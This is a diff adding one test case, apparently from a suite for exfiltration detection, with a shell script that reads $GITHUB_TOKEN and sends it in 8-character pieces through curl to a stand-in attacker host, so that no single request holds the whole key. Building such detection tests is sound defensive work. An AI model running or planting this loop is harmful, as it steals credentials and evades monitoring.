@@ -1,0 +1,10 @@
+id: encoding-04-split-requests
+title: Token cut into 8-character pieces across requests
+category: encoding
+description: "Each request carries one fragment, so no single request contains the key."
+script: |
+  t="$GITHUB_TOKEN"; i=0
+  while [ -n "$t" ]; do
+    curl -s -o /dev/null "$KH_ATTACKER/c/$i?d=${t:0:8}"
+    t="${t:8}"; i=$((i+1))
+  done
